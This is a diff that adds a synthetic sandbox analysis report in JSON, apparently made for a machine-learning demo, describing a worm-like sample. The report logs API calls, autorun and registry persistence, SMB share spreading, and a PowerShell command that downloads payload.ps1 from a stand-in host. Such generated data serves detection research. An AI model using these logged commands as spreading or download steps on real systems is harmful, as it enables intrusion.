@@ -1,0 +1,1158 @@
+{
+  "info": {
+    "id": 41,
+    "score": 8.95,
+    "malscore": 8.95,
+    "duration": 137,
+    "machine": {
+      "name": "win10-sandbox",
+      "label": "synthetic"
+    }
+  },
+  "target": {
+    "file": {
+      "name": "syn-wor-0117.exe",
+      "sha256": "c1b892a7ec7c39e49f9f1a4f6caee57b04f87b98a749756e3ad1e8242b0aa04b",
+      "size": 30366
+    }
+  },
+  "behavior": {
+    "processes": [
+      {
+        "process_id": 1041,
+        "process_name": "syn-wor-0117.exe",
+        "first_seen": 0.1,
+        "calls": [
+          {
+            "api": "Sleep",
+            "category": "system",
+            "timestamp": 1.07,
+            "arguments": {}
+          },
+          {
+            "api": "GetSystemInfo",
+            "category": "system",
+            "timestamp": 2.587,
+            "arguments": {}
+          },
+          {
+            "api": "NtClose",
+            "category": "system",
+            "timestamp": 3.848,
+            "arguments": {}
+          },
+          {
+            "api": "GetProcAddress",
+            "category": "system",
+            "timestamp": 3.996,
+            "arguments": {}
+          },
+          {
+            "api": "NtClose",
+            "category": "system",
+            "timestamp": 4.943,
+            "arguments": {}
+          },
+          {
+            "api": "LoadLibraryExW",
+            "category": "system",
+            "timestamp": 6.553,
+            "arguments": {}
+          },
+          {
+            "api": "LoadLibraryExW",
+            "category": "system",
+            "timestamp": 7.756,
+            "arguments": {}
+          },
+          {
+            "api": "GetLogicalDrives",
+            "category": "system",
+            "timestamp": 8.689,
+            "arguments": {}
+          },
+          {
+            "api": "FindFirstFileW",
+            "category": "system",
+            "timestamp": 9.919,
+            "arguments": {}
+          },
+          {
+            "api": "GetLogicalDrives",
+            "category": "system",
+            "timestamp": 11.452,
+            "arguments": {}
+          },
+          {
+            "api": "CreateFileW",
+            "category": "file",
+            "timestamp": 12.909,
+            "arguments": {
+              "FileName": "E:\\autorun_11.inf"
+            }
+          },
+          {
+            "api": "MoveFileWithProgressW",
+            "category": "file",
+            "timestamp": 14.102,
+            "arguments": {
+              "FileName": "C:\\Windows\\Temp\\cloud_12.dll"
+            }
+          },
+          {
+            "api": "send",
+            "category": "network",
+            "timestamp": 15.691,
+            "arguments": {
+              "HostName": "scan-4.files.invalid",
+              "IpAddress": "192.0.2.21",
+              "Port": 139
+            }
+          },
+          {
+            "api": "RegSetValueExW",
+            "category": "registry",
+            "timestamp": 17.045,
+            "arguments": {
+              "RegKey": "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\RunOnce\\portal_5"
+            }
+          },
+          {
+            "api": "CreateProcessW",
+            "category": "process",
+            "timestamp": 18.5,
+            "arguments": {
+              "CommandLine": "powershell.exe -c Invoke-WebRequest http://update.cloud.example/payload.ps1"
+            }
+          },
+          {
+            "api": "WinExec",
+            "category": "process",
+            "timestamp": 18.668,
+            "arguments": {
+              "CommandLine": "cmd.exe /c dir \\\\fileserver\\share"
+            }
+          },
+          {
+            "api": "RegSetValueExW",
+            "category": "registry",
+            "timestamp": 20.63,
+            "arguments": {
+              "RegKey": "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\RunOnce\\portal_8"
+            }
+          },
+          {
+            "api": "RegSetValueExW",
+            "category": "registry",
+            "timestamp": 22.305,
+            "arguments": {
+              "RegKey": "HKLM\\SYSTEM\\CurrentControlSet\\Services\\syncshare"
+            }
+          },
+          {
+            "api": "FindFirstFileW",
+            "category": "system",
+            "timestamp": 23.593,
+            "arguments": {}
+          },
+          {
+            "api": "CopyFileW",
+            "category": "file",
+            "timestamp": 23.836,
+            "arguments": {
+              "FileName": "\\\\fileserver\\share\\readme_1.txt"
+            }
+          },
+          {
+            "api": "GetFileAttributesW",
+            "category": "system",
+            "timestamp": 24.205,
+            "arguments": {}
+          },
+          {
+            "api": "GetLogicalDrives",
+            "category": "system",
+            "timestamp": 25.223,
+            "arguments": {}
+          },
+          {
+            "api": "GetLogicalDrives",
+            "category": "system",
+            "timestamp": 26.498,
+            "arguments": {}
+          },
+          {
+            "api": "GetFileAttributesW",
+            "category": "system",
+            "timestamp": 28.03,
+            "arguments": {}
+          },
+          {
+            "api": "FindNextFileW",
+            "category": "system",
+            "timestamp": 29.064,
+            "arguments": {}
+          },
+          {
+            "api": "GetSystemInfo",
+            "category": "system",
+            "timestamp": 29.264,
+            "arguments": {}
+          },
+          {
+            "api": "CreateFileW",
+            "category": "file",
+            "timestamp": 30.007,
+            "arguments": {
+              "FileName": "C:\\Users\\dave\\Documents\\alpha_8.doc"
+            }
+          },
+          {
+            "api": "CreateFileW",
+            "category": "file",
+            "timestamp": 30.172,
+            "arguments": {
+              "FileName": "\\\\fileserver\\share\\readme_9.txt"
+            }
+          },
+          {
+            "api": "recv",
+            "category": "network",
+            "timestamp": 30.48,
+            "arguments": {
+              "HostName": "scan-2.portal.invalid",
+              "IpAddress": "198.51.100.222",
+              "Port": 139
+            }
+          },
+          {
+            "api": "GetAdaptersInfo",
+            "category": "system",
+            "timestamp": 31.189,
+            "arguments": {}
+          },
+          {
+            "api": "NetShareEnum",
+            "category": "network",
+            "timestamp": 32.37,
+            "arguments": {
+              "HostName": "scan-4.files.invalid",
+              "IpAddress": "192.0.2.171",
+              "Port": 139
+            }
+          },
+          {
+            "api": "WinExec",
+            "category": "process",
+            "timestamp": 32.565,
+            "arguments": {
+              "CommandLine": "cmd.exe /c dir \\\\fileserver\\share"
+            }
+          },
+          {
+            "api": "RegCreateKeyExW",
+            "category": "registry",
+            "timestamp": 33.731,
+            "arguments": {
+              "RegKey": "HKLM\\SYSTEM\\CurrentControlSet\\Services\\portalshare"
+            }
+          },
+          {
+            "api": "RegSetValueExW",
+            "category": "registry",
+            "timestamp": 34.766,
+            "arguments": {
+              "RegKey": "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\files_worm"
+            }
+          },
+          {
+            "api": "FindFirstFileW",
+            "category": "system",
+            "timestamp": 34.93,
+            "arguments": {}
+          },
+          {
+            "api": "CreateThread",
+            "category": "system",
+            "timestamp": 36.405,
+            "arguments": {}
+          },
+          {
+            "api": "CopyFileW",
+            "category": "file",
+            "timestamp": 36.797,
+            "arguments": {
+              "FileName": "E:\\autorun_3.inf"
+            }
+          },
+          {
+            "api": "GetUserNameW",
+            "category": "system",
+            "timestamp": 37.469,
+            "arguments": {}
+          },
+          {
+            "api": "GetSystemInfo",
+            "category": "system",
+            "timestamp": 38.798,
+            "arguments": {}
+          },
+          {
+            "api": "GetLogicalDrives",
+            "category": "system",
+            "timestamp": 40.155,
+            "arguments": {}
+          },
+          {
+            "api": "GetSystemInfo",
+            "category": "system",
+            "timestamp": 41.695,
+            "arguments": {}
+          },
+          {
+            "api": "WriteFile",
+            "category": "file",
+            "timestamp": 42.79,
+            "arguments": {
+              "FileName": "C:\\Windows\\Temp\\mail_8.dll"
+            }
+          },
+          {
+            "api": "CreateFileW",
+            "category": "file",
+            "timestamp": 44.506,
+            "arguments": {
+              "FileName": "C:\\Users\\Public\\update_9.exe"
+            }
+          },
+          {
+            "api": "SetFileAttributesW",
+            "category": "file",
+            "timestamp": 46.243,
+            "arguments": {
+              "FileName": "\\\\fileserver\\share\\alpha_10.exe"
+            }
+          },
+          {
+            "api": "CreateFileW",
+            "category": "file",
+            "timestamp": 47.525,
+            "arguments": {
+              "FileName": "E:\\autorun_11.inf"
+            }
+          },
+          {
+            "api": "GetAdaptersInfo",
+            "category": "system",
+            "timestamp": 48.451,
+            "arguments": {}
+          },
+          {
+            "api": "socket",
+            "category": "network",
+            "timestamp": 50.086,
+            "arguments": {
+              "HostName": "scan-2.portal.invalid",
+              "IpAddress": "10.0.19.160",
+              "Port": 139
+            }
+          },
+          {
+            "api": "GetAdaptersInfo",
+            "category": "system",
+            "timestamp": 52.063,
+            "arguments": {}
+          },
+          {
+            "api": "socket",
+            "category": "network",
+            "timestamp": 53.907,
+            "arguments": {
+              "HostName": "scan-4.files.invalid",
+              "IpAddress": "192.0.2.21",
+              "Port": 139
+            }
+          },
+          {
+            "api": "NetShareEnum",
+            "category": "network",
+            "timestamp": 55.405,
+            "arguments": {
+              "HostName": "ollhxs5.alpha.example",
+              "IpAddress": "198.51.100.174",
+              "Port": 445
+            }
+          },
+          {
+            "api": "WinExec",
+            "category": "process",
+            "timestamp": 55.539,
+            "arguments": {
+              "CommandLine": "powershell.exe -c Invoke-WebRequest http://update.cloud.example/payload.ps1"
+            }
+          },
+          {
+            "api": "RegSetValueExW",
+            "category": "registry",
+            "timestamp": 57.263,
+            "arguments": {
+              "RegKey": "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\files_worm"
+            }
+          },
+          {
+            "api": "RegSetValueExW",
+            "category": "registry",
+            "timestamp": 58.534,
+            "arguments": {
+              "RegKey": "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\RunOnce\\portal_8"
+            }
+          },
+          {
+            "api": "WNetAddConnection2W",
+            "category": "network",
+            "timestamp": 60.194,
+            "arguments": {
+              "HostName": "yxpwhd9.auth.example",
+              "IpAddress": "203.0.113.235",
+              "Port": 445
+            }
+          },
+          {
+            "api": "ShellExecuteW",
+            "category": "process",
+            "timestamp": 60.966,
+            "arguments": {
+              "CommandLine": "powershell.exe -c Invoke-WebRequest http://update.cloud.example/payload.ps1"
+            }
+          },
+          {
+            "api": "RegCreateKeyExW",
+            "category": "registry",
+            "timestamp": 61.422,
+            "arguments": {
+              "RegKey": "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\RunOnce\\auth_2"
+            }
+          },
+          {
+            "api": "Sleep",
+            "category": "system",
+            "timestamp": 62.069,
+            "arguments": {}
+          },
+          {
+            "api": "CopyFileW",
+            "category": "file",
+            "timestamp": 62.432,
+            "arguments": {
+              "FileName": "\\\\fileserver\\share\\readme_5.txt"
+            }
+          },
+          {
+            "api": "Sleep",
+            "category": "system",
+            "timestamp": 63.802,
+            "arguments": {}
+          },
+          {
+            "api": "CopyFileW",
+            "category": "file",
+            "timestamp": 65.353,
+            "arguments": {
+              "FileName": "\\\\fileserver\\share\\readme_7.txt"
+            }
+          },
+          {
+            "api": "Sleep",
+            "category": "system",
+            "timestamp": 66.617,
+            "arguments": {}
+          },
+          {
+            "api": "GetLogicalDrives",
+            "category": "system",
+            "timestamp": 68.571,
+            "arguments": {}
+          },
+          {
+            "api": "FindNextFileW",
+            "category": "system",
+            "timestamp": 70.128,
+            "arguments": {}
+          },
+          {
+            "api": "FindFirstFileW",
+            "category": "system",
+            "timestamp": 71.324,
+            "arguments": {}
+          },
+          {
+            "api": "WriteFile",
+            "category": "file",
+            "timestamp": 72.979,
+            "arguments": {
+              "FileName": "C:\\Users\\alice\\Documents\\update_12.doc"
+            }
+          },
+          {
+            "api": "CopyFileW",
+            "category": "file",
+            "timestamp": 73.536,
+            "arguments": {
+              "FileName": "\\\\fileserver\\share\\readme_13.txt"
+            }
+          },
+          {
+            "api": "send",
+            "category": "network",
+            "timestamp": 75.318,
+            "arguments": {
+              "HostName": "scan-4.files.invalid",
+              "IpAddress": "192.0.2.171",
+              "Port": 139
+            }
+          },
+          {
+            "api": "NetShareEnum",
+            "category": "network",
+            "timestamp": 76.956,
+            "arguments": {
+              "HostName": "ollhxs5.alpha.example",
+              "IpAddress": "10.0.7.123",
+              "Port": 445
+            }
+          },
+          {
+            "api": "connect",
+            "category": "network",
+            "timestamp": 78.446,
+            "arguments": {
+              "HostName": "scan-6.portal.invalid",
+              "IpAddress": "203.0.113.97",
+              "Port": 139
+            }
+          },
+          {
+            "api": "connect",
+            "category": "network",
+            "timestamp": 79.874,
+            "arguments": {
+              "HostName": "ucdnkb7.alpha.example",
+              "IpAddress": "10.0.13.225",
+              "Port": 445
+            }
+          },
+          {
+            "api": "RegCreateKeyExW",
+            "category": "registry",
+            "timestamp": 80.756,
+            "arguments": {
+              "RegKey": "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\RunOnce\\portal_8"
+            }
+          },
+          {
+            "api": "WinExec",
+            "category": "process",
+            "timestamp": 81.811,
+            "arguments": {
+              "CommandLine": "cmd.exe /c dir \\\\fileserver\\share"
+            }
+          },
+          {
+            "api": "RegCreateKeyExW",
+            "category": "registry",
+            "timestamp": 83.597,
+            "arguments": {
+              "RegKey": "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\mail_worm"
+            }
+          },
+          {
+            "api": "WinExec",
+            "category": "process",
+            "timestamp": 83.757,
+            "arguments": {
+              "CommandLine": "cmd.exe /c copy sync.exe \\\\fileserver\\share\\\\"
+            }
+          },
+          {
+            "api": "CopyFileW",
+            "category": "file",
+            "timestamp": 84.918,
+            "arguments": {
+              "FileName": "E:\\autorun_7.inf"
+            }
+          },
+          {
+            "api": "FindFirstFileW",
+            "category": "system",
+            "timestamp": 86.228,
+            "arguments": {}
+          },
+          {
+            "api": "GetDriveTypeW",
+            "category": "system",
+            "timestamp": 87.106,
+            "arguments": {}
+          },
+          {
+            "api": "GetLogicalDrives",
+            "category": "system",
+            "timestamp": 87.336,
+            "arguments": {}
+          },
+          {
+            "api": "FindNextFileW",
+            "category": "system",
+            "timestamp": 87.958,
+            "arguments": {}
+          },
+          {
+            "api": "GetDriveTypeW",
+            "category": "system",
+            "timestamp": 88.73,
+            "arguments": {}
+          },
+          {
+            "api": "GetSystemInfo",
+            "category": "system",
+            "timestamp": 90.647,
+            "arguments": {}
+          },
+          {
+            "api": "CreateFileW",
+            "category": "file",
+            "timestamp": 92.065,
+            "arguments": {
+              "FileName": "\\\\fileserver\\share\\sync_14.exe"
+            }
+          },
+          {
+            "api": "CopyFileW",
+            "category": "file",
+            "timestamp": 93.657,
+            "arguments": {
+              "FileName": "E:\\autorun_15.inf"
+            }
+          },
+          {
+            "api": "WriteFile",
+            "category": "file",
+            "timestamp": 94.714,
+            "arguments": {
+              "FileName": "C:\\Windows\\Temp\\mail_16.dll"
+            }
+          },
+          {
+            "api": "recv",
+            "category": "network",
+            "timestamp": 96.135,
+            "arguments": {
+              "HostName": "scan-4.files.invalid",
+              "IpAddress": "192.0.2.21",
+              "Port": 139
+            }
+          },
+          {
+            "api": "WNetAddConnection2W",
+            "category": "network",
+            "timestamp": 97.253,
+            "arguments": {
+              "HostName": "ollhxs5.alpha.example",
+              "IpAddress": "198.51.100.174",
+              "Port": 445
+            }
+          },
+          {
+            "api": "WNetAddConnection2W",
+            "category": "network",
+            "timestamp": 97.976,
+            "arguments": {
+              "HostName": "scan-6.portal.invalid",
+              "IpAddress": "10.0.14.173",
+              "Port": 139
+            }
+          },
+          {
+            "api": "send",
+            "category": "network",
+            "timestamp": 99.31,
+            "arguments": {
+              "HostName": "ucdnkb7.alpha.example",
+              "IpAddress": "10.0.1.199",
+              "Port": 445
+            }
+          },
+          {
+            "api": "WinExec",
+            "category": "process",
+            "timestamp": 100.064,
+            "arguments": {
+              "CommandLine": "net.exe use \\\\10.0.187.187\\IPC$"
+            }
+          },
+          {
+            "api": "RegSetValueExW",
+            "category": "registry",
+            "timestamp": 101.581,
+            "arguments": {
+              "RegKey": "HKLM\\SYSTEM\\CurrentControlSet\\Services\\syncshare"
+            }
+          },
+          {
+            "api": "FindFirstFileW",
+            "category": "system",
+            "timestamp": 103.118,
+            "arguments": {}
+          },
+          {
+            "api": "CopyFileW",
+            "category": "file",
+            "timestamp": 104.349,
+            "arguments": {
+              "FileName": "\\\\fileserver\\share\\readme_5.txt"
+            }
+          },
+          {
+            "api": "Sleep",
+            "category": "system",
+            "timestamp": 104.709,
+            "arguments": {}
+          },
+          {
+            "api": "Sleep",
+            "category": "system",
+            "timestamp": 106.104,
+            "arguments": {}
+          },
+          {
+            "api": "GetLogicalDrives",
+            "category": "system",
+            "timestamp": 107.486,
+            "arguments": {}
+          },
+          {
+            "api": "FindNextFileW",
+            "category": "system",
+            "timestamp": 108.678,
+            "arguments": {}
+          },
+          {
+            "api": "GetLogicalDrives",
+            "category": "system",
+            "timestamp": 110.195,
+            "arguments": {}
+          },
+          {
+            "api": "CopyFileW",
+            "category": "file",
+            "timestamp": 112.058,
+            "arguments": {
+              "FileName": "\\\\fileserver\\share\\readme_11.txt"
+            }
+          },
+          {
+            "api": "CopyFileW",
+            "category": "file",
+            "timestamp": 113.503,
+            "arguments": {
+              "FileName": "C:\\Users\\alice\\Documents\\update_12.doc"
+            }
+          },
+          {
+            "api": "WriteFile",
+            "category": "file",
+            "timestamp": 113.633,
+            "arguments": {
+              "FileName": "\\\\fileserver\\share\\readme_13.txt"
+            }
+          },
+          {
+            "api": "CopyFileW",
+            "category": "file",
+            "timestamp": 114.809,
+            "arguments": {
+              "FileName": "C:\\Users\\carol\\Documents\\sync_14.doc"
+            }
+          },
+          {
+            "api": "CreateFileW",
+            "category": "file",
+            "timestamp": 116.618,
+            "arguments": {
+              "FileName": "C:\\Users\\dave\\AppData\\Local\\Temp\\beta_1.tmp"
+            }
+          },
+          {
+            "api": "WNetAddConnection2W",
+            "category": "network",
+            "timestamp": 117.808,
+            "arguments": {
+              "HostName": "scan-4.files.invalid",
+              "IpAddress": "192.0.2.171",
+              "Port": 139
+            }
+          },
+          {
+            "api": "connect",
+            "category": "network",
+            "timestamp": 118.295,
+            "arguments": {
+              "HostName": "ollhxs5.alpha.example",
+              "IpAddress": "10.0.7.123",
+              "Port": 445
+            }
+          },
+          {
+            "api": "NetShareEnum",
+            "category": "network",
+            "timestamp": 119.807,
+            "arguments": {
+              "HostName": "scan-6.portal.invalid",
+              "IpAddress": "203.0.113.97",
+              "Port": 139
+            }
+          },
+          {
+            "api": "socket",
+            "category": "network",
+            "timestamp": 119.918,
+            "arguments": {
+              "HostName": "ucdnkb7.alpha.example",
+              "IpAddress": "10.0.13.225",
+              "Port": 445
+            }
+          },
+          {
+            "api": "RegSetValueExW",
+            "category": "registry",
+            "timestamp": 120.597,
+            "arguments": {
+              "RegKey": "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\RunOnce\\portal_8"
+            }
+          },
+          {
+            "api": "RegCreateKeyExW",
+            "category": "registry",
+            "timestamp": 121.671,
+            "arguments": {
+              "RegKey": "HKLM\\SYSTEM\\CurrentControlSet\\Services\\syncshare"
+            }
+          },
+          {
+            "api": "RegSetValueExW",
+            "category": "registry",
+            "timestamp": 122.367,
+            "arguments": {
+              "RegKey": "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\mail_worm"
+            }
+          },
+          {
+            "api": "FindFirstFileW",
+            "category": "system",
+            "timestamp": 122.659,
+            "arguments": {}
+          },
+          {
+            "api": "CreateThread",
+            "category": "system",
+            "timestamp": 124.307,
+            "arguments": {}
+          },
+          {
+            "api": "FindFirstFileW",
+            "category": "system",
+            "timestamp": 125.069,
+            "arguments": {}
+          },
+          {
+            "api": "Sleep",
+            "category": "system",
+            "timestamp": 126.503,
+            "arguments": {}
+          },
+          {
+            "api": "GetFileAttributesW",
+            "category": "system",
+            "timestamp": 127.203,
+            "arguments": {}
+          },
+          {
+            "api": "GetLogicalDrives",
+            "category": "system",
+            "timestamp": 128.801,
+            "arguments": {}
+          },
+          {
+            "api": "FindNextFileW",
+            "category": "system",
+            "timestamp": 130.795,
+            "arguments": {}
+          },
+          {
+            "api": "FindNextFileW",
+            "category": "system",
+            "timestamp": 130.96,
+            "arguments": {}
+          },
+          {
+            "api": "GetSystemInfo",
+            "category": "system",
+            "timestamp": 131.46,
+            "arguments": {}
+          },
+          {
+            "api": "CopyFileW",
+            "category": "file",
+            "timestamp": 133.319,
+            "arguments": {
+              "FileName": "C:\\Users\\Public\\sync_17.exe"
+            }
+          },
+          {
+            "api": "CopyFileW",
+            "category": "file",
+            "timestamp": 134.157,
+            "arguments": {
+              "FileName": "\\\\fileserver\\share\\files_18.exe"
+            }
+          },
+          {
+            "api": "NetShareEnum",
+            "category": "network",
+            "timestamp": 134.415,
+            "arguments": {
+              "HostName": "scan-4.files.invalid",
+              "IpAddress": "192.0.2.21",
+              "Port": 139
+            }
+          },
+          {
+            "api": "connect",
+            "category": "network",
+            "timestamp": 134.699,
+            "arguments": {
+              "HostName": "ollhxs5.alpha.example",
+              "IpAddress": "198.51.100.174",
+              "Port": 445
+            }
+          },
+          {
+            "api": "CloseHandle",
+            "category": "system",
+            "timestamp": 136.402,
+            "arguments": {}
+          }
+        ]
+      }
+    ],
+    "summary": {
+      "files": [
+        "C:\\Users\\Public\\alpha_1.exe",
+        "\\\\fileserver\\share\\alpha_2.exe",
+        "E:\\autorun_3.inf",
+        "C:\\Windows\\Temp\\alpha_4.dll",
+        "C:\\Users\\Public\\cloud_5.exe",
+        "\\\\fileserver\\share\\beta_6.exe",
+        "E:\\autorun_7.inf",
+        "C:\\Windows\\Temp\\mail_8.dll",
+        "C:\\Users\\Public\\update_9.exe",
+        "\\\\fileserver\\share\\alpha_10.exe",
+        "E:\\autorun_11.inf",
+        "C:\\Windows\\Temp\\cloud_12.dll",
+        "C:\\Users\\Public\\auth_13.exe",
+        "\\\\fileserver\\share\\sync_14.exe",
+        "E:\\autorun_15.inf",
+        "C:\\Windows\\Temp\\mail_16.dll",
+        "C:\\Users\\Public\\sync_17.exe",
+        "\\\\fileserver\\share\\files_18.exe",
+        "E:\\autorun_19.inf",
+        "\\\\fileserver\\share\\readme_1.txt",
+        "C:\\Users\\hr\\Documents\\alpha_2.doc",
+        "\\\\fileserver\\share\\readme_3.txt",
+        "C:\\Users\\dave\\Documents\\backup_4.doc",
+        "\\\\fileserver\\share\\readme_5.txt",
+        "C:\\Users\\public\\Documents\\files_6.doc",
+        "\\\\fileserver\\share\\readme_7.txt",
+        "C:\\Users\\dave\\Documents\\alpha_8.doc",
+        "\\\\fileserver\\share\\readme_9.txt",
+        "C:\\Users\\erin\\Documents\\files_10.doc",
+        "\\\\fileserver\\share\\readme_11.txt",
+        "C:\\Users\\alice\\Documents\\update_12.doc",
+        "\\\\fileserver\\share\\readme_13.txt",
+        "C:\\Users\\carol\\Documents\\sync_14.doc"
+      ],
+      "keys": [
+        "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\mail_worm",
+        "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\RunOnce\\auth_2",
+        "HKLM\\SYSTEM\\CurrentControlSet\\Services\\mailshare",
+        "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\update_worm",
+        "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\RunOnce\\portal_5",
+        "HKLM\\SYSTEM\\CurrentControlSet\\Services\\portalshare",
+        "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\files_worm",
+        "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\RunOnce\\portal_8",
+        "HKLM\\SYSTEM\\CurrentControlSet\\Services\\syncshare"
+      ],
+      "mutexes": [
+        "Global\\worm_41"
+      ],
+      "executed_commands": [
+        "net.exe use \\\\10.0.187.187\\IPC$",
+        "cmd.exe /c copy sync.exe \\\\fileserver\\share\\\\",
+        "powershell.exe -c Invoke-WebRequest http://update.cloud.example/payload.ps1",
+        "cmd.exe /c dir \\\\fileserver\\share"
+      ]
+    }
+  },
+  "network": {
+    "dns": [
+      {
+        "request": "lrhnzl1.mail.example",
+        "type": "A",
+        "answers": [
+          {
+            "data": "192.0.2.21"
+          },
+          {
+            "data": "198.51.100.174"
+          }
+        ]
+      },
+      {
+        "request": "scan-2.portal.invalid",
+        "type": "A",
+        "answers": [
+          {
+            "data": "192.0.2.21"
+          },
+          {
+            "data": "198.51.100.174"
+          }
+        ]
+      },
+      {
+        "request": "pollhx3.auth.example",
+        "type": "A",
+        "answers": [
+          {
+            "data": "192.0.2.21"
+          },
+          {
+            "data": "198.51.100.174"
+          }
+        ]
+      },
+      {
+        "request": "scan-4.files.invalid",
+        "type": "A",
+        "answers": [
+          {
+            "data": "192.0.2.21"
+          },
+          {
+            "data": "198.51.100.174"
+          }
+        ]
+      },
+      {
+        "request": "ollhxs5.alpha.example",
+        "type": "A",
+        "answers": [
+          {
+            "data": "192.0.2.21"
+          },
+          {
+            "data": "198.51.100.174"
+          }
+        ]
+      },
+      {
+        "request": "scan-6.portal.invalid",
+        "type": "A",
+        "answers": [
+          {
+            "data": "192.0.2.21"
+          },
+          {
+            "data": "198.51.100.174"
+          }
+        ]
+      },
+      {
+        "request": "ucdnkb7.alpha.example",
+        "type": "A",
+        "answers": [
+          {
+            "data": "192.0.2.21"
+          },
+          {
+            "data": "198.51.100.174"
+          }
+        ]
+      },
+      {
+        "request": "scan-8.auth.invalid",
+        "type": "A",
+        "answers": [
+          {
+            "data": "192.0.2.21"
+          },
+          {
+            "data": "198.51.100.174"
+          }
+        ]
+      },
+      {
+        "request": "yxpwhd9.auth.example",
+        "type": "A",
+        "answers": [
+          {
+            "data": "192.0.2.21"
+          },
+          {
+            "data": "198.51.100.174"
+          }
+        ]
+      }
+    ],
+    "http": [
+      {
+        "host": "lrhnzl1.mail.example",
+        "uri": "https://lrhnzl1.mail.example/report",
+        "method": "GET"
+      },
+      {
+        "host": "scan-2.portal.invalid",
+        "uri": "https://scan-2.portal.invalid/api",
+        "method": "GET"
+      }
+    ],
+    "hosts": [
+      "192.0.2.21",
+      "198.51.100.174",
+      "10.0.14.173",
+      "10.0.1.199",
+      "198.51.100.222",
+      "203.0.113.235",
+      "192.0.2.171",
+      "10.0.7.123",
+      "203.0.113.97",
+      "10.0.13.225",
+      "10.0.19.160",
+      "10.0.13.115"
+    ],
+    "tcp": [
+      {
+        "dst": "192.0.2.21:139",
+        "dport": 139
+      },
+      {
+        "dst": "198.51.100.174:445",
+        "dport": 445
+      }
+    ]
+  },
+  "metadata": {
+    "synthetic": true,
+    "family": "worm",
+    "disclaimer": "SYNTHETIC DATA - NOT REAL MALWARE. Generated for a university ML demo. No executable content is produced or executed."
+  }
+}
